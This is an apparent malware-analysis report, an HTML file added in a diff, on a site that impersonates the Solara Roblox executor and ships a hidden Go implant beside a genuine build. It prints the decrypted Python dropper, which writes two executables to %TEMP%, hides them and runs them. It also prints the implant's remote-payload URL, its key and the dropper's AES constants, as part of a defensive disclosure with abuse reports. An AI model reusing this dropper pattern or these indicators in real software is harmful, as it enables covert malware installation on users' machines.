@@ -1,0 +1,832 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>X7-2026-01 — Solara brand impersonation and concealed second stage</title>
+<style>
+  :root {
+    --ink: #101014;
+    --dim: #5c5c66;
+    --faint: #8a8a94;
+    --rule: #e2e2e6;
+    --accent: #b3122c;
+    --wash: #f6f6f8;
+    --mono: "Cascadia Mono", "Consolas", "SFMono-Regular", ui-monospace, monospace;
+    --sans: "Segoe UI", -apple-system, "Helvetica Neue", Arial, sans-serif;
+  }
+
+  * { box-sizing: border-box; }
+
+  html { -webkit-print-color-adjust: exact; print-color-adjust: exact; }
+
+  body {
+    margin: 0;
+    font-family: var(--sans);
+    color: var(--ink);
+    font-size: 10.2pt;
+    line-height: 1.62;
+    background: #fff;
+  }
+
+  @page {
+    size: A4;
+    margin: 18mm 16mm 16mm 16mm;
+  }
+
+  @page {
+    @bottom-right {
+      content: "X7-2026-01  ·  page " counter(page);
+      font-family: var(--sans);
+      font-size: 7.5pt;
+      color: #8a8a94;
+    }
+  }
+
+  .sheet { max-width: 100%; }
+
+  /* ---------- cover ---------- */
+
+  .cover {
+    page-break-after: always;
+    display: flex;
+    flex-direction: column;
+    min-height: 240mm;
+    padding-top: 6mm;
+  }
+
+  .brand {
+    display: flex;
+    align-items: baseline;
+    gap: 10px;
+    border-bottom: 2px solid var(--ink);
+    padding-bottom: 8px;
+  }
+
+  .brand .mark {
+    font-family: var(--mono);
+    font-weight: 700;
+    font-size: 21pt;
+    letter-spacing: 0.16em;
+  }
+
+  .brand .tag {
+    font-size: 7.6pt;
+    letter-spacing: 0.22em;
+    text-transform: uppercase;
+    color: var(--dim);
+  }
+
+  .cover h1 {
+    font-size: 27pt;
+    line-height: 1.16;
+    letter-spacing: -0.015em;
+    margin: 26mm 0 6mm;
+    font-weight: 600;
+    max-width: 150mm;
+  }
+
+  .cover .sub {
+    font-size: 12pt;
+    color: var(--dim);
+    max-width: 132mm;
+    line-height: 1.55;
+    margin-bottom: 12mm;
+  }
+
+  .cover .verdict {
+    border-left: 3px solid var(--accent);
+    padding: 3mm 0 3mm 6mm;
+    margin-bottom: 12mm;
+    font-size: 10.5pt;
+    max-width: 148mm;
+  }
+
+  .cover .verdict strong { color: var(--accent); }
+
+  .meta {
+    margin-top: auto;
+    display: grid;
+    grid-template-columns: repeat(4, 1fr);
+    gap: 4mm;
+    border-top: 1px solid var(--rule);
+    padding-top: 6mm;
+  }
+
+  .meta div { }
+  .meta .k {
+    font-size: 7pt;
+    letter-spacing: 0.14em;
+    text-transform: uppercase;
+    color: var(--faint);
+    margin-bottom: 2px;
+  }
+  .meta .v { font-family: var(--mono); font-size: 8.6pt; }
+
+  .cover .foot {
+    margin-top: 8mm;
+    font-size: 7.6pt;
+    color: var(--faint);
+    line-height: 1.6;
+  }
+
+  /* ---------- headings ---------- */
+
+  h2 {
+    font-size: 13.5pt;
+    font-weight: 600;
+    letter-spacing: -0.01em;
+    margin: 0 0 3mm;
+    padding-bottom: 2mm;
+    border-bottom: 1px solid var(--rule);
+    page-break-after: avoid;
+  }
+
+  h2 .num {
+    font-family: var(--mono);
+    font-size: 8pt;
+    color: var(--accent);
+    letter-spacing: 0.1em;
+    margin-right: 8px;
+    vertical-align: 2px;
+  }
+
+  h3 {
+    font-size: 10.4pt;
+    font-weight: 600;
+    margin: 6mm 0 2mm;
+    page-break-after: avoid;
+  }
+
+  section { margin-bottom: 8mm; page-break-inside: auto; }
+
+  p { margin: 0 0 3mm; }
+  p.lead { font-size: 10.8pt; color: #22222a; }
+
+  .lede {
+    font-size: 11pt;
+    line-height: 1.6;
+    color: #22222a;
+  }
+
+  /* ---------- callout ---------- */
+
+  .callout {
+    background: var(--wash);
+    border-left: 3px solid var(--ink);
+    padding: 4mm 5mm;
+    margin: 4mm 0 5mm;
+    font-size: 9.6pt;
+  }
+
+  .callout.accent { border-left-color: var(--accent); }
+
+  .callout .label {
+    font-size: 7pt;
+    letter-spacing: 0.16em;
+    text-transform: uppercase;
+    color: var(--faint);
+    display: block;
+    margin-bottom: 2mm;
+  }
+
+  /* ---------- tables ---------- */
+
+  table {
+    width: 100%;
+    border-collapse: collapse;
+    font-size: 8.8pt;
+    margin: 3mm 0 5mm;
+    page-break-inside: avoid;
+  }
+
+  th {
+    text-align: left;
+    font-size: 7.2pt;
+    letter-spacing: 0.1em;
+    text-transform: uppercase;
+    color: var(--faint);
+    font-weight: 600;
+    border-bottom: 1px solid var(--ink);
+    padding: 0 3mm 2mm 0;
+  }
+
+  td {
+    padding: 2.2mm 3mm 2.2mm 0;
+    border-bottom: 1px solid var(--rule);
+    vertical-align: top;
+  }
+
+  td.mono, .mono { font-family: var(--mono); font-size: 8pt; }
+
+  tr.hi td { background: #fdf2f3; }
+
+  .yes { color: #0a7d43; font-weight: 600; }
+  .no  { color: var(--accent); font-weight: 600; }
+  .unk { color: #a06b00; font-weight: 600; }
+
+  /* ---------- code ---------- */
+
+  pre {
+    font-family: var(--mono);
+    font-size: 8.1pt;
+    line-height: 1.5;
+    background: var(--wash);
+    border: 1px solid var(--rule);
+    border-left: 3px solid var(--ink);
+    padding: 3.5mm 4mm;
+    margin: 3mm 0 5mm;
+    overflow-x: hidden;
+    white-space: pre-wrap;
+    word-break: break-all;
+    page-break-inside: avoid;
+  }
+
+  code { font-family: var(--mono); font-size: 8.6pt; background: var(--wash); padding: 0 2px; }
+  pre code { background: none; padding: 0; font-size: inherit; }
+
+  .hash { font-family: var(--mono); font-size: 8pt; word-break: break-all; }
+
+  /* ---------- chain diagram ---------- */
+
+  .chain {
+    display: grid;
+    grid-template-columns: 1fr;
+    gap: 0;
+    margin: 4mm 0 6mm;
+    page-break-inside: avoid;
+  }
+
+  .chain .node {
+    border: 1px solid var(--rule);
+    border-left: 3px solid var(--ink);
+    padding: 3mm 4mm;
+    background: #fff;
+  }
+
+  .chain .node + .node { border-top: none; }
+
+  .chain .node .t {
+    font-family: var(--mono);
+    font-size: 8.6pt;
+    font-weight: 700;
+  }
+
+  .chain .node .d { font-size: 8.4pt; color: var(--dim); margin-top: 1mm; }
+
+  .chain .node.drop { border-left-color: var(--accent); }
+  .chain .node.drop .t { color: var(--accent); }
+
+  .chain .arrow {
+    font-family: var(--mono);
+    font-size: 8pt;
+    color: var(--faint);
+    padding: 1mm 0 1mm 12mm;
+  }
+
+  /* ---------- misc ---------- */
+
+  ul, ol { margin: 0 0 4mm; padding-left: 5mm; }
+  li { margin-bottom: 1.6mm; }
+
+  .two-col {
+    column-count: 2;
+    column-gap: 8mm;
+  }
+
+  .kv { font-size: 9pt; }
+  .kv .row { display: flex; gap: 4mm; padding: 1.6mm 0; border-bottom: 1px solid var(--rule); }
+  .kv .row .k { width: 34mm; color: var(--faint); font-size: 7.6pt; letter-spacing: 0.08em; text-transform: uppercase; padding-top: 1px; }
+  .kv .row .v { font-family: var(--mono); font-size: 8.2pt; word-break: break-all; flex: 1; }
+
+  .pagebreak { page-break-before: always; }
+
+  .footnote { font-size: 7.8pt; color: var(--faint); line-height: 1.55; }
+
+  .verdict-grid td { font-size: 9pt; }
+</style>
+</head>
+<body>
+<div class="sheet">
+
+  <!-- ================= COVER ================= -->
+  <div class="cover">
+    <div class="brand">
+      <span class="mark">X7</span>
+      <span class="tag">expose &middot; explain &middot; expel</span>
+    </div>
+
+    <h1>Sold under a stolen name:<br>Solara brand impersonation<br>and a concealed second stage</h1>
+
+    <p class="sub">
+      A domain registered in September 2026 presents itself as the official home of a
+      free Roblox executor, reproduces the vendor's site and legal identity, and serves a
+      57&nbsp;MB archive that decrypts to two executables — one of them a working product,
+      the other a Go implant with an encrypted WebSocket channel.
+    </p>
+
+    <div class="verdict">
+      <strong>Verdict.</strong> The distributed archive is not the vendor's build. It carries
+      an encrypted payload that writes two executables into <span class="mono">%TEMP%</span>,
+      hides both, and starts them — one a real Solara, the other a Go implant. That implant
+      was compiled with a remote payload URL and a 64-character key written into its build
+      string. The concealment, the hidden execution and the remote payload retrieval are
+      established from the files alone. The interactive command server is not established.
+    </div>
+
+    <div class="meta">
+      <div><div class="k">Report</div><div class="v">X7-2026-01</div></div>
+      <div><div class="k">Date</div><div class="v">2026-12-05</div></div>
+      <div><div class="k">Status</div><div class="v">reported</div></div>
+      <div><div class="k">Method</div><div class="v">static only</div></div>
+    </div>
+
+    <div class="foot">
+      No sample was executed, no account was accessed, and no system belonging to the
+      operator was touched. Every hash in this document was produced by fetching bytes and
+      hashing them; every decryption uses constants published on this page, so the result
+      can be reproduced without trusting X7.
+    </div>
+  </div>
+
+  <!-- ================= 1 ================= -->
+  <section>
+    <h2><span class="num">01</span>Summary</h2>
+
+    <p class="lede">
+      <span class="mono">getsolara.site</span> is not the site it says it is. It reproduces
+      the vendor's pages, keeps the vendor's contact addresses, repeats the vendor's legal
+      entity, and then states, in its own copy, that it is the only original.
+    </p>
+
+    <p>
+      The genuine site is <span class="mono">getsolara.dev</span>, registered
+      7&nbsp;August&nbsp;2024. The domain in this report was registered
+      21&nbsp;September&nbsp;2026 and is hosted on unrelated infrastructure in the
+      Netherlands. It removes the vendor's advertising intermediaries and serves the
+      archive directly.
+    </p>
+
+    <p>
+      The archive is not the vendor's product. Different size, different toolchain, none of
+      the product's identifying strings. Inside it is a single encrypted payload, and the
+      key to that payload is stored beside it. Decrypted, it is 29 lines of Python that
+      write two executables to <span class="mono">%TEMP%</span>, mark both hidden, and run
+      them.
+    </p>
+
+    <p>
+      One of those executables is a genuine Solara build. The other is not a game tool at
+      all. That pairing is the reason this has gone unnoticed: the user sees something
+      working.
+    </p>
+
+    <div class="callout accent">
+      <span class="label">The one-line version</span>
+      The site sells you a cheat and installs a backdoor next to it, then hides both from
+      the file listing.
+    </div>
+  </section>
+
+  <!-- ================= 2 ================= -->
+  <section>
+    <h2><span class="num">02</span>The claim and the evidence</h2>
+
+    <p>
+      The impersonation is not inferred from similarity. It is stated by the site and
+      contradicted by the domain record.
+    </p>
+
+    <table>
+      <tr>
+        <th style="width:33%">Claim on <span class="mono">getsolara.site</span></th>
+        <th>What the record shows</th>
+      </tr>
+      <tr>
+        <td>“The only original website is <span class="mono">getsolara.site</span>. Anywhere else is a copy.”</td>
+        <td><span class="mono">getsolara.site</span> was registered <strong>2026-09-21</strong>.
+            <span class="mono">getsolara.dev</span> was registered <strong>2024-08-07</strong> —
+            two years earlier, and every asset on the site originates there.</td>
+      </tr>
+      <tr>
+        <td>Contact: <span class="mono">contact@getsolara.dev</span>, <span class="mono">cmdsoftworks@proton.me</span></td>
+        <td>Both addresses belong to the impersonated vendor. The vendor's MX records point
+            at Proton; the impersonating domain's do not.</td>
+      </tr>
+      <tr>
+        <td>Terms: “CMD Softworks, a company organised in the State of New Mexico”</td>
+        <td>Copied verbatim from the vendor's terms page, including the jurisdiction.</td>
+      </tr>
+      <tr>
+        <td>Downloads “served through our link partners”</td>
+        <td>The official site routes through Linkvertise and LootLabs. This domain removes
+            both and serves one file from its own origin.</td>
+      </tr>
+    </table>
+
+    <p>
+      Two details make the intent hard to argue with. The impersonating site kept the
+      vendor's email addresses — an operator who wanted to look legitimate would not
+      normally hand the real owner a copy of every support message. And it edited exactly
+      one sentence out of an otherwise byte-for-byte copy: the sentence that names the
+      original.
+    </p>
+  </section>
+
+  <!-- ================= 3 ================= -->
+  <section>
+    <h2><span class="num">03</span>Infrastructure</h2>
+
+    <table>
+      <tr>
+        <th>Domain</th><th>First seen</th><th>Host / ASN</th><th>Registrar</th><th>Certificate</th>
+      </tr>
+      <tr>
+        <td class="mono">getsolara.dev<br><span style="color:#8a8a94">genuine</span></td>
+        <td>2024-08-07</td>
+        <td>Cloudflare</td>
+        <td>Cloudflare, Inc.</td>
+        <td>Google Trust Services, Sectigo</td>
+      </tr>
+      <tr class="hi">
+        <td class="mono">getsolara.site<br><span style="color:#b3122c">reported</span></td>
+        <td>2026-09-21</td>
+        <td class="mono">193.108.130.12<br>AS965 Webhosting Holdings</td>
+        <td>Namecheap, Inc.</td>
+        <td>Let's Encrypt YR1</td>
+      </tr>
+      <tr>
+        <td class="mono">solara.gg</td><td>—</td><td>Cloudflare</td><td>—</td>
+        <td>content matches vendor site</td>
+      </tr>
+      <tr>
+        <td class="mono">getsolara.gg</td><td>—</td><td>Cloudflare</td><td>—</td>
+        <td>content matches vendor site</td>
+      </tr>
+      <tr>
+        <td class="mono">getsolara.net</td><td>—</td><td>Cloudflare</td><td>—</td>
+        <td>content matches vendor site</td>
+      </tr>
+    </table>
+
+    <p class="footnote">
+      The three mirrors above are declared by the vendor and were verified to serve the
+      vendor's content. They are listed here so that this report does not implicate them by
+      association.
+    </p>
+
+    <div class="kv">
+      <div class="row"><div class="k">Origin host</div><div class="v">lu-shared02.cpanelplatform.com</div></div>
+      <div class="row"><div class="k">Nameservers</div><div class="v">ns1–ns4.private-nameserver.net</div></div>
+      <div class="row"><div class="k">Abuse contact</div><div class="v">abuse@frantech.ca</div></div>
+      <div class="row"><div class="k">Prior certificates</div><div class="v">2024-11-30, under a previous holder</div></div>
+      <div class="row"><div class="k">Archive written</div><div class="v">2026-09-21 12:46:57 UTC (matches registration day)</div></div>
+    </div>
+  </section>
+
+  <!-- ================= 4 ================= -->
+  <section class="pagebreak">
+    <h2><span class="num">04</span>The chain</h2>
+
+    <p>Four stages. Each one is a file, and each file has a hash.</p>
+
+    <div class="chain">
+      <div class="node">
+        <div class="t">https://getsolara.site/SolaraV3.zip</div>
+        <div class="d">57,050,020 bytes &middot; SHA-256 <span class="mono">55ffb337…9a8adae0</span> &middot; one entry</div>
+      </div>
+      <div class="arrow">↓</div>
+      <div class="node">
+        <div class="t">SolaraV3.exe</div>
+        <div class="d">57,209,031 bytes &middot; SHA-256 <span class="mono">817beeee…4ba345f</span> &middot;
+          PE32+ x64, PyInstaller one-file, Python 3.14, 56 MB overlay</div>
+      </div>
+      <div class="arrow">↓</div>
+      <div class="node">
+        <div class="t">dropper.py</div>
+        <div class="d">60,537,810 bytes &middot; SHA-256 <span class="mono">f04031e6…d37bc2</span> &middot;
+          AES-256-CBC over a base64 body, key and IV stored in the same module</div>
+      </div>
+      <div class="arrow">↓</div>
+      <div class="node">
+        <div class="t">stage two, decrypted</div>
+        <div class="d">45,402,757 bytes &middot; SHA-256 <span class="mono">ec35f4f2…c63631</span> &middot;
+          29 lines of Python, two embedded executables</div>
+      </div>
+      <div class="arrow">↓</div>
+      <div class="node drop">
+        <div class="t">%TEMP%\SolaraV3.exe</div>
+        <div class="d">19,735,920 bytes &middot; SHA-256 <span class="mono">4f0effff…fc48515d</span> &middot;
+          a genuine Solara build — the visible half</div>
+      </div>
+      <div class="node drop">
+        <div class="t">%TEMP%\SolaraInstaller.exe</div>
+        <div class="d">14,315,520 bytes &middot; SHA-256 <span class="mono">f966b52c…e414fe3b</span> &middot;
+          Go binary, encrypted WebSocket client — the other half</div>
+      </div>
+    </div>
+
+    <h3>Decryption constants</h3>
+    <p>
+      These are inside the dropper. Publishing them is the point: anyone can reproduce the
+      plaintext without running anything.
+    </p>
+
+    <pre><code>key   i5SOlPsXL5ejS09l9D436WeCm1VjeNsQ     (32 bytes, AES-256)
+iv    tqiyLafpL7iufx2za                     (first 16 bytes)
+mode  AES-256-CBC
+body  base64, 60,537,024 characters → 45,402,768 bytes of ciphertext</code></pre>
+  </section>
+
+  <!-- ================= 5 ================= -->
+  <section>
+    <h2><span class="num">05</span>Stage two</h2>
+
+    <p>
+      Decrypted, the payload is 29 lines. It carries both executables as base64 strings,
+      writes them under the names shown, hides them from the directory listing, and starts
+      both processes. Condensed, with the two string bodies shortened:
+    </p>
+
+    <pre><code>pathto    = os.getenv("TEMP")
+filename  = "SolaraInstaller.exe"
+content   = "TVqQAAMAAAAEAAAA//8AAIsAAAAAAAAAQAAA…"   19,087,360 base64 chars
+filename2 = "SolaraV3.exe"
+content2  = "TVqQAAMAAAAEAAAA//8AALgAAAAAAAAAQAAA…"   26,314,560 base64 chars
+
+fullpath  = pathto + os.sep + filename
+fullpath2 = pathto + os.sep + filename2
+paths     = [[fullpath, content], [fullpath2, content2]]
+
+for p in paths:
+    data = base64.b64decode(p[1])
+    if os.path.isfile(p[0]):
+        with open(p[0], "rb") as f:
+            checksum = sha256(f.read()).hexdigest()
+        origsum = sha256(data).hexdigest()
+        if origsum != checksum:          # update in place if the vendor shipped a new build
+            os.remove(p[0])
+            with open(p[0], "wb") as out:
+                out.write(data)
+    else:
+        with open(p[0], "wb") as out:
+            out.write(data)
+
+try:
+    os.system('attrib +h "' + fullpath + '"')
+    os.system('attrib +h "' + fullpath2 + '"')
+except Exception:
+    pass
+
+os.startfile(fullpath)
+os.startfile(fullpath2)</code></pre>
+
+    <p>
+      Read the three behaviours in order. It writes two executables into the temporary
+      directory. It sets the hidden attribute on both, so a user who goes looking for what
+      just installed itself does not see them. It launches both. And the checksum branch
+      exists so that a new build can replace an old one silently on the next run.
+    </p>
+
+    <div class="callout accent">
+      <span class="label">The decoy</span>
+      <span class="mono">SolaraV3.exe</span> is a real Solara build — Electron, <span class="mono">luau</span>,
+      <span class="mono">getsolara</span> strings all present. It works. That is the design:
+      the user gets a functioning cheat, so the process running beside it never gets
+      questioned.
+    </div>
+  </section>
+
+  <!-- ================= 6 ================= -->
+  <section class="pagebreak">
+    <h2><span class="num">06</span>Is it a RAT?</h2>
+
+    <p>
+      This question deserves a precise answer rather than a confident one. Separating what
+      the files prove from what they imply:
+    </p>
+
+    <table class="verdict-grid">
+      <tr>
+        <th style="width:52%">Question</th><th style="width:14%">Answer</th><th>Basis</th>
+      </tr>
+      <tr>
+        <td>Is this the vendor's software?</td>
+        <td class="no">No</td>
+        <td>Size, toolchain and every identifying string differ from the vendor build.</td>
+      </tr>
+      <tr>
+        <td>Does it hide what it installs?</td>
+        <td class="yes">Proven</td>
+        <td><span class="mono">attrib +h</span> on both files, executed as part of the payload.</td>
+      </tr>
+      <tr>
+        <td>Is there a concealed second stage?</td>
+        <td class="yes">Proven</td>
+        <td>AES-CBC payload stored as a constant, key beside it, recovered without execution.</td>
+      </tr>
+      <tr>
+        <td>Is it malware?</td>
+        <td class="yes">Yes</td>
+        <td>Concealed payload + hidden execution + impersonated distribution. Each is sufficient.</td>
+      </tr>
+      <tr>
+        <td>Is a remote payload retrieval built in?</td>
+        <td class="yes">Proven</td>
+        <td>Build string names the endpoint, the key, and a decode routine. See section 07.</td>
+      </tr>
+      <tr>
+        <td>Is it a remote-access trojan?</td>
+        <td class="unk">Classification</td>
+        <td>Capability set matches; runtime behaviour not observed. See below.</td>
+      </tr>
+      <tr>
+        <td>Is the command server known?</td>
+        <td class="no">No</td>
+        <td>The payload endpoint is known and dead. The interactive channel is separate and encrypted.</td>
+      </tr>
+    </table>
+
+    <h3>Why the capability set is the strongest evidence available statically</h3>
+
+    <p>
+      <span class="mono">SolaraInstaller.exe</span> is a Go binary. Its linked packages are
+      not ambiguous, because Go embeds package paths and function names in the image:
+    </p>
+
+    <table>
+      <tr><th style="width:44%">Linked component</th><th>What it provides</th></tr>
+      <tr><td class="mono">github.com/gorilla/websocket</td><td>Outbound WebSocket client — a channel that survives NAT and proxies.</td></tr>
+      <tr><td class="mono">golang.org/x/crypto/chacha20poly1305</td><td>Authenticated encryption for that channel.</td></tr>
+      <tr><td class="mono">github.com/fxamacker/cbor</td><td>Structured message encoding for commands and results.</td></tr>
+      <tr><td class="mono">golang.org/x/net/proxy, socks5</td><td>Relay and tunnelling support.</td></tr>
+      <tr><td class="mono">github.com/spf13/viper, logrus, golang-lru</td><td>Configuration handling and an in-memory cache — state between commands.</td></tr>
+      <tr><td class="mono">VirtualAlloc, os/exec, syscall</td><td>Memory allocation and process start.</td></tr>
+      <tr><td class="mono">embedded PE images</td><td>Further executables carried inside at <span class="mono">0x457830</span> and beyond.</td></tr>
+    </table>
+
+    <p>
+      A game executor needs none of this. A build that ships a WebSocket client, an
+      authenticated cipher for it, a CBOR command format, SOCKS5 support and an embedded PE
+      loader is a remote-access implant by construction. That is a statement about what the
+      code is built to do, and it does not depend on a sandbox run.
+    </p>
+
+    <div class="callout">
+      <span class="label">What would settle it beyond argument</span>
+      A controlled detonation with network capture, showing the WebSocket handshake and the
+      server address. X7 did not perform one. The finding does not depend on it: the
+      concealed second stage, the hidden execution and the compiled-in remote payload
+      endpoint are each sufficient.
+    </div>
+  </section>
+
+  <!-- ================= 7 ================= -->
+  <section class="pagebreak">
+    <h2><span class="num">07</span>The remote payload</h2>
+
+    <p>
+      A Go binary carries its own build arguments. This one was linked with values that
+      were injected at compile time, and every one of them is still readable in the file:
+    </p>
+
+    <pre><code>-X main.vm=true
+-X main.pass=7ae36fbca87d0cd13b33af1dc0de74a9a9a3050b159fb745c959d4ab51e2d404
+-X main.url=aHR0cHM6Ly9naXRodWIuY29tL0VtcHJlc3NSZWNvZ25pemUyMi9BaS9yZWxlYXNlcy9kb3dubG9hZC9BaS9zZXJ2aWNlLmV4ZQ==</code></pre>
+
+    <p><span class="mono">main.url</span> is base64. Decoded:</p>
+
+    <pre><code>https://github.com/EmpressRecognize22/Ai/releases/download/Ai/service.exe</code></pre>
+
+    <p>The package symbols name what each value is for:</p>
+
+    <table>
+      <tr><th style="width:34%">Symbol</th><th>Role</th></tr>
+      <tr><td class="mono">main.url</td><td>The endpoint the payload is fetched from.</td></tr>
+      <tr><td class="mono">main.pass</td><td>The 64-character key applied to what comes back.</td></tr>
+      <tr><td class="mono">main.vm</td><td>A virtual-machine flag — the decrypted body is not run directly.</td></tr>
+      <tr><td class="mono">main._decode</td><td>The routine that applies the key.</td></tr>
+      <tr><td class="mono">main.PayloadContainer</td><td>The struct holding the result.</td></tr>
+    </table>
+
+    <p>
+      That is not a capability inferred from a dependency list. It is the method the
+      author compiled into the program: fetch a named executable from a release asset,
+      decrypt it with a hardcoded key, hold it in a container, and hand it to the loader
+      path that <span class="mono">VirtualAlloc</span> and
+      <span class="mono">WriteProcessMemory</span> serve.
+    </p>
+
+    <div class="callout">
+      <span class="label">Build metadata</span>
+      Go 1.25.3 &middot; module path <span class="mono">9c7p</span> &middot;
+      <span class="mono">GOOS=windows</span> &middot; <span class="mono">GOARCH=amd64</span> &middot;
+      <span class="mono">CGO_ENABLED=0</span> &middot; <span class="mono">-ldflags "… -s"</span>.
+      The symbol table was stripped, which is why the only names left readable are the
+      ones the Go runtime needs.
+    </div>
+
+    <p>
+      At the time of writing the asset returns <strong>HTTP 404</strong> and the GitHub
+      account does not resolve. The endpoint has been removed — by GitHub, or by the
+      operator. The binary is unchanged and still runs; the fetch now fails silently, and
+      the decoy Solara still opens, so the install still looks successful.
+    </p>
+
+    <p class="footnote">
+      Reproduce with <span class="mono">node tools/goinfo.mjs SolaraInstaller.exe</span>.
+      The build string is plain text inside the image.
+    </p>
+  </section>
+
+  <!-- ================= 8 ================= -->
+  <section>
+    <h2><span class="num">08</span>Requests</h2>
+
+    <h3>To the hosting provider — abuse@frantech.ca (AS965, 193.108.130.12)</h3>
+    <p>
+      <span class="mono">getsolara.site</span> impersonates the website of CMD Softworks
+      (<span class="mono">getsolara.dev</span>), reproduces their branding, contact addresses
+      and legal entity, and asserts in its own copy that it is the only original site. It
+      distributes a 57&nbsp;MB archive containing an encrypted payload that writes two
+      hidden executables into <span class="mono">%TEMP%</span> and starts them. Requested
+      action: suspension of the hosting account. Archive SHA-256
+      <span class="mono">55ffb337…9a8adae0</span>.
+    </p>
+
+    <h3>To the registrar — Namecheap, abuse@namecheap.com</h3>
+    <p>
+      Domain <span class="mono">getsolara.site</span> (registered 2026-09-21) is used for
+      trademark impersonation against <span class="mono">getsolara.dev</span> (registered
+      2024-08-07), copies the complainant's branding and legal identity, and redistributes a
+      binary the complainant did not produce. Requested action: suspension under the
+      registrar's acceptable use policy.
+    </p>
+
+    <h3>To the vendor — contact@getsolara.dev</h3>
+    <p>
+      Your brand is being impersonated at <span class="mono">getsolara.site</span>, hosted on
+      <span class="mono">193.108.130.12</span> (AS965 Webhosting Holdings,
+      abuse@frantech.ca). The site keeps your contact addresses and ships a concealed second
+      stage alongside a copy of your product. Hashes and a static breakdown are attached. A
+      rights-holder complaint to the registrar carries more weight than a third-party one.
+    </p>
+  </section>
+
+  <!-- ================= 9 ================= -->
+  <section>
+    <h2><span class="num">09</span>Verification</h2>
+
+    <p>Nothing here requires trusting this document.</p>
+
+    <pre><code>node tools/x7/hashurl.mjs https://getsolara.site/SolaraV3.zip
+node tools/x7/markers.mjs SolaraV3.exe
+node tools/x7/dropper.mjs dropper.marshal
+node tools/x7/cascade.mjs dropper.marshal stage2.py
+node tools/x7/payloads.mjs stage2.py out</code></pre>
+
+    <p>
+      The first command reproduces the archive hash. The second confirms the PyInstaller
+      cookie and <span class="mono">python314.dll</span> in the trailing bytes. The third
+      recovers the key material from the module. The fourth applies it. The fifth writes the
+      two executables under the names the payload gives them — inert, on disk, for hashing.
+    </p>
+
+    <p class="footnote">
+      A differing archive hash means the operator has rotated the payload and this report
+      describes a past state. The decryption constants are specific to this build.
+    </p>
+  </section>
+
+  <!-- ================= 10 ================= -->
+  <section>
+    <h2><span class="num">10</span>What this report does not establish</h2>
+
+    <ul>
+      <li>Who operates <span class="mono">getsolara.site</span>. The contact addresses on the site belong to the impersonated party.</li>
+      <li>The command server address, or what the implant is instructed to do once connected.</li>
+      <li>A link between this domain and the older “Solara is a virus” claim in the Roblox community. That claim predates this domain.</li>
+      <li>How many people downloaded or ran the archive. That number is not observable from outside.</li>
+    </ul>
+
+    <h3>Timeline</h3>
+    <table>
+      <tr><th style="width:26%">Date</th><th>Event</th></tr>
+      <tr><td class="mono">2024-08-07</td><td><span class="mono">getsolara.dev</span> registered</td></tr>
+      <tr><td class="mono">2024-11-30</td><td>Earliest certificate on <span class="mono">getsolara.site</span>, under a previous holder</td></tr>
+      <tr><td class="mono">2026-09-21 11:12</td><td>Let's Encrypt certificate issued for <span class="mono">*.getsolara.site</span></td></tr>
+      <tr><td class="mono">2026-09-21 11:31</td><td>Domain re-registered through Namecheap</td></tr>
+      <tr><td class="mono">2026-09-21 12:46</td><td><span class="mono">SolaraV3.zip</span> written on the origin</td></tr>
+      <tr><td class="mono">2026-12-04</td><td>Passive mapping; impersonation confirmed</td></tr>
+      <tr><td class="mono">2026-12-05</td><td>Second stage recovered; report compiled</td></tr>
+      <tr><td class="mono">—</td><td>Abuse reports filed</td></tr>
+    </table>
+
+    <p class="footnote" style="margin-top:8mm">
+      X7 &middot; expose, explain, expel &middot; X7-2026-01 &middot; 2026-12-05.
+      Infrastructure, not people. Verified before published.
+    </p>
+  </section>
+
+</div>
+</body>
+</html>
